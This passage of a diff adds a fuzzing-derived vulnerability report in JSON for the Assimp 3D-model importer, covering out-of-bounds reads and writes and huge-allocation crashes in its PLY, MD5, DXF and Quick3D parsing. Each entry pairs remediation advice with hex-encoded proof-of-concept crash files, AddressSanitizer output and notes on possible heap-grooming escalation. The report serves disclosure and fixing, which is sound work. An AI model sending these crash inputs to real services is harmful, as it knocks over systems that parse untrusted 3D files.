+   "exploitation_en": "Attack scenario: services parsing untrusted 3D files. Exploit: a PLY binary header declaring 3 vertices plus face indices out of range (this POC: face index count 0x17 / indices pointing outside the vertex block) -> TriangulateMesh memcpy goes OOB while collecting vertices -> SEGV. Low bar (single file, no interaction). Honest assessment: DoS under ASan; in theory heap grooming could steer the OOB copy toward attacker-controlled data to seek code execution, but this evidence chain stops at memory corruption/DoS, not RCE.",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary malformed face indices -> memcpy SEGV (206B representative)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820330a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e64696365730a656e645f6865616465720a0000000000000000000000000000803f0000000000000000000000000000803f0000000017000000000100000002000000",
+     "poc_file": "id:000008,sig:06,src:000008,time:2314,execs:2630,op:quick,pos:193",
+     "terminal_output": "Reading 206 bytes from afl_crashes/id:000008,sig:06,src:000008,time:2314,execs:2630,op:quick,pos:193\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Entering post processing pipeline\nAddressSanitizer:DEADLYSIGNAL\n=================================================================\n==144790==ERROR: AddressSanitizer: SEGV on unknown address 0x7b9835c67d4c (pc 0x7f57be0c09a0 ...)\n==144790==The signal is caused by a READ memory access.\n    #0 0x7f57be0c09a0  string/../sysdeps/x86_64/multiarch/memmove-vec-unaligned-erms.S:416\n    #1 0x561340bd286b in __asan_memcpy .../asan_interceptors_memintrinsics.cpp:63:3\n    #2 0x5613425e9cc0 in Assimp::TriangulateProcess::TriangulateMesh(aiMesh*) /src/assimp/code/PostProcessing/TriangulateProcess.cpp:384:35\n    #3 0x5613425e7dfa in Assimp::TriangulateProcess::Execute(aiScene*) /src/assimp/code/PostProcessing/TriangulateProcess.cpp:191:18\n    #4 0x5613424582a0 in Assimp::BaseProcess::ExecuteOnScene(Assimp::Importer*) /src/assimp/code/Common/BaseProcess.cpp:78:9\n    #5 0x561340d19baa in Assimp::Importer::ApplyPostProcessing(unsigned int) /src/assimp/code/Common/Importer.cpp:807:22\nAddressSanitizer can not provide additional info.\nSUMMARY: AddressSanitizer: SEGV string/../sysdeps/x86_64/multiarch/memmove-vec-unaligned-erms.S:416\n==144790==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000008,sig:06,src:000008,time:2314,execs:2630,op:quick,pos:193",
+    "id:000022,sig:06,src:000008,time:16825,execs:9270,op:ext_UO,pos:157"
+   ],
+   "related_crash_count": 2,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-7",
+   "title_en": "Quick3D material/mesh counts unbounded -> vector::reserve requests ~2.19 TB -> allocation abort (OOM DoS)",
+   "severity": "medium",
+   "type": "allocation_size_too_big",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/AssetLib/Q3D/Q3DLoader.cpp:141 in Q3DImporter::InternReadFile (std::vector<Material>::reserve)",
+   "cwe": "CWE-789",
+   "root_cause_en": "Right after the Quick3D header magic ('quick3Do'/'quick3Ds'), the 4-byte fields numMeshes/numMats/numTextures are taken straight from the input (Q3DLoader.cpp:130-135) and used without bounds checks in materials.reserve(numMats)/meshes.reserve(numMeshes) (line 141). The POC steers these fields to large numbers embedded in FBX payload bytes, so reserve requests 0x1fc8ef7fca0 ≈ 2.19 TB (another variant ≈1.71 TB), exceeding the ASan allocation cap -> allocation-size-too-big abort.",
+   "impact_en": "A 258-byte file triggers an astronomical reserve and aborts the process: unauthenticated resource-exhaustion DoS.",
+   "remediation_en": "Before reserve/allocating, validate numMeshes/numMats/numTextures against the remaining file length and enforce hard caps (or stream objects with push_back instead of pre-reserving).",
+   "exploitation_en": "Exploit: input starts with 'quick3Do' (the POC mixes 'quick3Do' with an FBX binary block); after Q3DImporter::CanRead matches, InternReadFile reserves with the 4-byte counters at input offsets 10/14/18 -> allocation-size-too-big -> abort. Honest assessment: pure resource-exhaustion DoS; no OOB access, no RCE.",
+   "trigger_paths": [
+    {
+     "path_name_en": "Quick3D header + FBX payload (258B representative)",
+     "poc_hex": "717569636b33446f4642582042696e6172792020001a00e81c000063000000000000000000000012464258486561646572457874656e73696f6e5600000001000000050000000a46425856657273696f6e49e81c000000000000000000000000000000b60000000000000000000000074f626a65637473a90000000300000020000000054d6f64656c4ce8030000000000005308000000526f6f744e6f646553050000004d6f64656c000000000000000000000000000201000000000000000000000b436f6e6e656374696f6e73f50000000300000019000000014353020000004f4f4ce8030000000000004c000000000000000000000000000000000000000000",
+     "poc_file": "id:000002,sig:06,src:000009,time:3087,execs:12130,op:ext_UO,pos:0",
+     "terminal_output": "Reading 258 bytes from afl_crashes/id:000002,sig:06,src:000009,time:3087,execs:12130,op:ext_UO,pos:0\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Quick3D Importer.\nInfo,  T0: Import root directory is './'\nInfo,  T0: Quick3D File format version: FB\n=================================================================\n==144642==ERROR: AddressSanitizer: requested allocation size 0x1fc8ef7fca0 (0x1fc8ef80ca0 after adjustments for alignment, red zones etc.) exceeds maximum supported size of 0x10000000000 (thread T0)\n    #6 0x5618f0509af9 in Assimp::Q3DImporter::InternReadFile(...) /src/assimp/code/AssetLib/Q3D/Q3DLoader.cpp:141:15\n    #7 0x5618f09f40e0 in Assimp::BaseImporter::ReadFile(...) /src/assimp/code/Common/BaseImporter.cpp:111:9\n==144642==HINT: if you don't care about these errors you may set allocator_may_return_null=1\nSUMMARY: AddressSanitizer: allocation-size-too-big /src/assimp/code/AssetLib/Q3D/Q3DLoader.cpp:141:15 in Assimp::Q3DImporter::InternReadFile(...)\n==144642==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000002,sig:06,src:000009,time:3087,execs:12130,op:ext_UO,pos:0",
+    "id:000003,sig:06,src:000009,time:3092,execs:12131,op:ext_UO,pos:0",
+    "id:000044,sig:06,src:000008,time:71486,execs:19089,op:havoc,rep:2"
+   ],
+   "related_crash_count": 3,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-8",
+   "title_en": "MD5 mesh comment-stripping RemoveLineComments strncmp OOB read (1B) -- first MD5-importer memory-safety finding",
+   "severity": "high",
+   "type": "heap-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/Common/RemoveComments.cpp:72 CommentRemover::RemoveLineComments -> strncmp (via MD5Importer::LoadMD5MeshFile, MD5Loader.cpp:352)",
+   "cwe": "CWE-125",
+   "root_cause_en": "The MD5 importer slurps the whole file into mBuffer (here 236 bytes, via LoadFileIntoMemory) and hands it to CommentRemover::RemoveLineComments to strip '//' comments. At RemoveComments.cpp:72 it compares the comment marker with strncmp(szBuffer, szComment, len) while scanning the line; when the end of a line sits at the very end of the buffer (not NUL/newline terminated), strncmp reads 1 byte past the 236-byte region. ASan: READ of size 1 at 0 bytes after 236-byte region.",
+   "impact_en": "A genuine OOB read: can crash the process (ASan abort); the leaked byte participates in strncmp so there is marginal heap-content disclosure / parsing difference. The input also contains DXF fragments but is picked by the MD5 importer, showing content sniffing is very permissive.",
+   "remediation_en": "Ensure LoadFileIntoMemory NUL-terminates its buffer (allocate +1 and write '\\0'), or use bounded comparison in RemoveLineComments that explicitly checks for end-of-buffer; add end-of-buffer guards in RemoveComments.cpp.",
+   "exploitation_en": "Exploit: input contains an MD5 signature/`MD5Version` fragment (the POC text embeds 'MD5Version 10') selecting the MD5 importer; the file ends without a line terminator so RemoveLineComments reads 1 byte OOB in strncmp while scanning the last line -> ASan abort. Honest assessment: 1-byte OOB read mainly yields DoS; at best a heap-infoleak with grooming, no RCE.",
+   "trigger_paths": [
+    {
+     "path_name_en": "DXF/MD5 mixed text, no line terminator at end (235B)",
+     "poc_hex": "300a53454354494f4e0a320a454e5449544945530a300a504f4c594c494e450a380a300a36360a310a37300a36340a37310a330a37320a6e616d653d226d657465310a300a5645525445580a380a300a31300a302e300a32300a302e300a33300a302e300a300a5645525445580a380a300a31300a312e300a32300a302e300a33300a302e300a300a5645525445580a380a300a31300a302e304d443556657273696f6e2031300a0a32300a312e300a33300a302e300a300a5645525445580a380a300a37310a310a37320a320a37330a330a300a534551454e440a300a454e445345430a300a454f460a",
+     "poc_file": "id:000008,sig:06,src:000011,time:74042,execs:105793,op:havoc,rep:2",
+     "terminal_output": "Reading 235 bytes from afl_crashes/id:000008,sig:06,src:000011,time:74042,execs:105793,op:havoc,rep:2\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Doom 3 / MD5 Mesh Importer.\n=================================================================\n==144800==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7c3f247e0b2c at pc 0x55e61830cd35 ...\nREAD of size 1 at 0x7c3f247e0b2c thread T0\n    #0 0x55e61830cd34 in strncmp .../sanitizer_common_interceptors.inc:536:3\n    #1 0x55e619caf97a in Assimp::CommentRemover::RemoveLineComments(char const*, char*, char) /src/assimp/code/Common/RemoveComments.cpp:72:14\n    #2 0x55e618a2a532 in Assimp::MD5Importer::LoadMD5MeshFile() /src/assimp/code/AssetLib/MD5/MD5Loader.cpp:352:5\n    #3 0x55e618a1f3ba in Assimp::MD5Importer::InternReadFile(...) /src/assimp/code/AssetLib/MD5/MD5Loader.cpp:158:13\n0x7c3f247e0b2c is located 0 bytes after 236-byte region [0x7c3f247e0a40,0x7c3f247e0b2c)\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/assimp/code/Common/RemoveComments.cpp:72:14 in Assimp::CommentRemover::RemoveLineComments(char const*, char*, char)\n==144800==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000008,sig:06,src:000011,time:74042,execs:105793,op:havoc,rep:2"
+   ],
+   "related_crash_count": 1,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-9",
+   "title_en": "DXF POLYLINE vertex count (group code 71) unbounded -> reserve 26.4 GB allocation abort (OOM DoS)",
+   "severity": "medium",
+   "type": "out_of_memory_oversized_allocation",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/AssetLib/DXF/DXFLoader.cpp:630 in DXFImporter::ParsePolyLine (std::vector<aiVector3f>::reserve)",
+   "cwe": "CWE-789",
+   "root_cause_en": "For a DXF POLYLINE entity, group code 71 (optional vertex count) and 72 (optional face count) are parsed straight from text into a signed integer, then ParsePolyLine directly calls line.positions.reserve(vguess)/line.indices.reserve(iguess) (DXFLoader.cpp:628-635) with no bounds check. The POC sets 71=3333333333333333333, making reserve request 0x6279ffffc ≈ 26.4 GB -> ASan out-of-memory abort.",
+   "impact_en": "A 211-byte file makes the process request a 26.4 GB allocation and abort: unauthenticated resource-exhaustion DoS. The DXF textual parser is broadly reachable via content sniffing.",
+   "remediation_en": "Bounds-check group codes 71/72 and reconcile the reserve with the amount of data actually present in the file; treat out-of-range values as an error.",
+   "exploitation_en": "Exploit: craft DXF text (SECTION/ENTITIES/POLYLINE) and put a huge decimal number after group code 71 (the POC embeds 3333333333333333333) -> ParseEntities->ParsePolyLine reserve -> OOM abort. Honest assessment: pure resource-exhaustion DoS, no OOB, no RCE.",
+   "trigger_paths": [
+    {
+     "path_name_en": "DXF POLYLINE group-code-71 huge count (211B)",
+     "poc_hex": "300a53454354494f4e0a320a454e5449544945530a300a504f4c594c494e450a380a300a36360a310a37300a36340a37310a333333333333333333333333333333333333330a31300a302e300a32300a302e300a33300a302e300a300a5645525445580a380a300a31300a312e300a32300a302e300a33300a302e300a300a5645525445580a380a300a31300a302e300a32300a312e300a33300a302e300a300a5645525445580a380a300a37310a310a37320a320a37330a330a300a534551454e440a300a454e445360430a300a454f460a",
+     "poc_file": "id:000007,sig:06,src:000011,time:70978,execs:100574,op:havoc,rep:2",
+     "terminal_output": "Reading 211 bytes from afl_crashes/id:000007,sig:06,src:000011,time:70978,execs:100574,op:havoc,rep:2\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Drawing Interchange Format (DXF) Importer.\n=================================================================\n==144780==ERROR: AddressSanitizer: out of memory: allocator is trying to allocate 0x6279ffffc bytes\n    #4 0x5642b66a3117 in std::vector<aiVector3t<float>, ...>::reserve(unsigned long) /usr/.../bits/vector.tcc:78:22\n    #5 0x5642b69af854 in Assimp::DXFImporter::ParsePolyLine(...) /src/assimp/code/AssetLib/DXF/DXFLoader.cpp:630:28\n    #6 0x5642b699df76 in Assimp::DXFImporter::ParseEntities(...) /src/assimp/code/AssetLib/DXF/DXFLoader.cpp:532:13\n    #7 0x5642b699adb8 in Assimp::DXFImporter::InternReadFile(...) /src/assimp/code/AssetLib/DXF/DXFLoader.cpp:185:13\n==144780==HINT: if you don't care about these errors you may set allocator_may_return_null=1\nSUMMARY: AddressSanitizer: out-of-memory /src/assimp/code/AssetLib/DXF/DXFLoader.cpp:630:28 in Assimp::DXFImporter::ParsePolyLine(...)\n==144780==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000007,sig:06,src:000011,time:70978,execs:100574,op:havoc,rep:2"
+   ],
+   "related_crash_count": 1,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-10",
+   "title_en": "Malformed PLY mesh -> FindDegeneratesProcess face-index OOB read (4B) / SEGV",
+   "severity": "high",
+   "type": "heap-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/PostProcessing/FindDegenerates.cpp:194 in FindDegeneratesProcess::ExecuteOnMesh (aiVector3t<float>::operator==, vector3.inl:214)",
+   "cwe": "CWE-125",
+   "root_cause_en": "PLY faces reference vertices beyond the declared count (faces reference 4+ vertices while the mesh has only 3), producing an invalid mesh. During post-processing, FindDegeneratesProcess::ExecuteOnMesh (FindDegenerates.cpp:194) walks the in-face indices and compares mVertices[face.mIndices[t]] coordinates; operator== (vector3.inl:214) reads 4B at an OOB index (ASan: 4 bytes after a 40-byte region); an extreme variant SEGVs directly.",
+   "impact_en": "Real OOB read (2 files HBO + 1 file SEGV), deterministic crash under ASan. Usable as a crash / infoleak primitive; same root cause family as V11/V12 (unvalidated face indices).",
+   "remediation_en": "Validate face vertex indices at import time, and have FindDegenerates verify each face.mIndices[] before dereferencing mVertices.",
+   "exploitation_en": "Exploit: a cube.ply mutation whose face indices point outside the vertex block (POC: face index count area contains aberrant values such as 0x309) -> OOB read during FindDegenerates comparison -> ASan abort. Honest assessment: OOB read, crash/infoleak; no RCE.",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary OOB face indices (206B representative)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820330a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e64696365730a656e645f6865616465720a0000000000000000000000000000803f0000000000000000000000000000803f0000000003090000000100000002000000",
+     "poc_file": "id:000009,sig:06,src:000008,time:2321,execs:2631,op:quick,pos:194",
+     "terminal_output": "Reading 206 bytes from afl_crashes/id:000009,sig:06,src:000008,time:2321,execs:2631,op:quick,pos:194\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Entering post processing pipeline\n=================================================================\n==144810==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7b86f62e053c at pc 0x5587cc34c4a6 ...\nREAD of size 4 at 0x7b86f62e053c thread T0\n    #0 0x5587cc34c4a5 in aiVector3t<float>::operator==(aiVector3t<float> const&) const /src/assimp/include/assimp/vector3.inl:214:12\n    #1 0x5587cc34c4a5 in Assimp::FindDegeneratesProcess::ExecuteOnMesh(aiMesh*) /src/assimp/code/PostProcessing/FindDegenerates.cpp:194:58\n    #2 0x5587cc3488fe in Assimp::FindDegeneratesProcess::Execute(aiScene*) /src/assimp/code/PostProcessing/FindDegenerates.cpp:101:96\n0x7b86f62e053c is located 4 bytes after 40-byte region [0x7b86f62e0510,0x7b86f62e0538)\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/assimp/include/assimp/vector3.inl:214:12 in aiVector3t<float>::operator==(...) const\n==144810==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000009,sig:06,src:000008,time:2321,execs:2631,op:quick,pos:194",
+    "id:000010,sig:06,src:000008,time:2379,execs:2639,op:quick,pos:202",
+    "id:000041,sig:06,src:000008,time:56406,execs:16822,op:havoc,rep:4"
+   ],
+   "related_crash_count": 3,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-11",
+   "title_en": "Malformed PLY mesh -> GenVertexNormalsProcess OOB write (8B) into normal array",
+   "severity": "high",
+   "type": "heap-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/PostProcessing/GenVertexNormalsProcess.cpp:151 in GenVertexNormalsProcess::GenMeshVertexNormals (WRITE of size 8)",
+   "cwe": "CWE-787",
+   "root_cause_en": "PLY faces with out-of-range vertex indices reach GenVertexNormalsProcess::GenMeshVertexNormals; line 151 `pMesh->mNormals[face.mIndices[i]] = vNor;` writes the normal array at an out-of-range index. ASan: WRITE of size 8 at 96 bytes after a 36-byte region (mNormals was allocated for only 3 vertices but the index targets ~vertex 11). This is a clear heap out-of-bounds write.",
+   "impact_en": "A clear heap OOB write that can corrupt heap objects/metadata following the normal array; with heap grooming in an unhardened release build it is a write primitive that could be advanced toward code execution (under ASan it is a deterministic crash / DoS).",
+   "remediation_en": "(1) Validate in the PLY importer that face indices < mNumVertices; (2) in GenMeshVertexNormals check index validity and that the normal buffer covers the referenced vertex before writing mNormals[...].",
+   "exploitation_en": "Exploit: PLY binary face indices point far outside the vertex block (POC: aberrant index area near 0x0b; the OOB write lands 96 bytes past the 36-byte normal region) -> GenVertexNormals writes 8 bytes past mNormals at an attacker-selected relative offset. This is a repeatable OOB write; turning it into a controlled pointer write needs careful heap grooming and allocator-metadata knowledge. This evidence chain does not demonstrate that, so it is rated a high-severity memory-corruption primitive (potential RCE, unproven).",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary OOB-index normal write (206B representative)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820330a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e64696365730a656e645f6865616465720a0000000000000000000000000000803f0000000000000000000000000000803f0000000003000000000b00000002000000",
+     "poc_file": "id:000049,sig:06,src:000008,time:78289,execs:19910,op:havoc,rep:1",
+     "terminal_output": "Reading 206 bytes from afl_crashes/id:000049,sig:06,src:000008,time:78289,execs:19910,op:havoc,rep:1\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Entering post processing pipeline\nInfo,  T0: Points: 0, Lines: 0, Triangles: 1, Polygons: 0 (Meshes, X = removed)\nInfo,  T0: FindInvalidDataProcess finished. Found issues ...\n=================================================================\n==145314==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7b516a5e06d4 at pc 0x560ba5c04ef5 ...\nWRITE of size 8 at 0x7b516a5e06d4 thread T0\n    #0 0x560ba5c04ef4 in Assimp::GenVertexNormalsProcess::GenMeshVertexNormals(aiMesh*, unsigned int) /src/assimp/code/PostProcessing/GenVertexNormalsProcess.cpp:151:47\n    #1 0x560ba5c008a6 in Assimp::GenVertexNormalsProcess::Execute(aiScene*) /src/assimp/code/PostProcessing/GenVertexNormalsProcess.cpp:96:13\n0x7b516a5e06d4 is located 96 bytes after 36-byte region [0x7b516a5e0650,0x7b516a5e0674)\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/assimp/code/PostProcessing/GenVertexNormalsProcess.cpp:151:47 in Assimp::GenVertexNormalsProcess::GenMeshVertexNormals(aiMesh*, unsigned int)\n==145314==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000049,sig:06,src:000008,time:78289,execs:19910,op:havoc,rep:1"
+   ],
+   "related_crash_count": 1,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-12",
+   "title_en": "Malformed PLY mesh -> FindInvalidDataProcess OOB vector<bool> mask write -> SEGV",
+   "severity": "high",
+   "type": "segv",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/PostProcessing/FindInvalidDataProcess.cpp:329 in FindInvalidDataProcess::ProcessMesh (std::vector<bool> assignment)",
+   "cwe": "CWE-787",
+   "root_cause_en": "FindInvalidDataProcess::ProcessMesh builds dirtyMask of size mNumVertices and then executes dirtyMask[f.mIndices[i]] = false for every face index (FindInvalidDataProcess.cpp:329). When a PLY face index is out of range, the assignment writes past dirtyMask -> SEGV (ASan: WRITE on an unknown address; crash frame is std::_Bit_reference::operator=).",
+   "impact_en": "A real OOB write that SEGVs: deterministic DoS under ASan; in release builds it corrupts heap memory behind the vector<bool> mask (a bit-level OOB write primitive), a potential memory-corruption vector.",
+   "remediation_en": "(1) Validate face indices at import time; (2) in ProcessMesh check f.mIndices[i] < dirtyMask.size() before writing (or use a checked bitset).",
+   "exploitation_en": "Exploit: an OOB PLY face index makes dirtyMask[f.mIndices[i]]=false write OOB. The attacker controls f.mIndices values and thus the bit offset of the OOB write, corrupting neighbouring heap data. Honest assessment: the crash is deterministic; escalating to code execution would require precise heap layout and bit manipulation and is not demonstrated -- rated memory corruption / DoS.",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary OOB-index mask write (201B representative)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820330a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e64696365730a656e645f6865616465720a0000000000000000000000000000803f000000000000000000803f0000000003000000000100000002000000",
+     "poc_file": "id:000046,sig:06,src:000008,time:73744,execs:19421,op:havoc,rep:1",
+     "terminal_output": "Reading 201 bytes from afl_crashes/id:000046,sig:06,src:000008,time:73744,execs:19421,op:havoc,rep:1\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Entering post processing pipeline\nInfo,  T0: Points: 1, Lines: 0, Triangles: 0, Polygons: 0 (Meshes, X = removed)\nAddressSanitizer:DEADLYSIGNAL\n=================================================================\n==145284==ERROR: AddressSanitizer: SEGV on unknown address 0x7bea5bee04b0 (pc 0x55c84280ecce ...)\n==145284==The signal is caused by a WRITE memory access.\n    #0 0x55c84280ecce in std::_Bit_reference::operator=(bool) /usr/lib/gcc/.../stl_bvector.h:95:8\n    #1 0x55c84280ecce in Assimp::FindInvalidDataProcess::ProcessMesh(aiMesh*) /src/assimp/code/PostProcessing/FindInvalidDataProcess.cpp:329:38\n    #2 0x55c84280d084 in Assimp::FindInvalidDataProcess::Execute(aiScene*) /src/assimp/code/PostProcessing/FindInvalidDataProcess.cpp:120:22\nAddressSanitizer can not provide additional info.\nSUMMARY: AddressSanitizer: SEGV /src/assimp/code/PostProcessing/FindInvalidDataProcess.cpp:329:38 in Assimp::FindInvalidDataProcess::ProcessMesh(aiMesh*)\n==145284==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000046,sig:06,src:000008,time:73744,execs:19421,op:havoc,rep:1"
+   ],
+   "related_crash_count": 1,
+   "verify_status": "confirmed_vul"
+  }
+ ]
+}
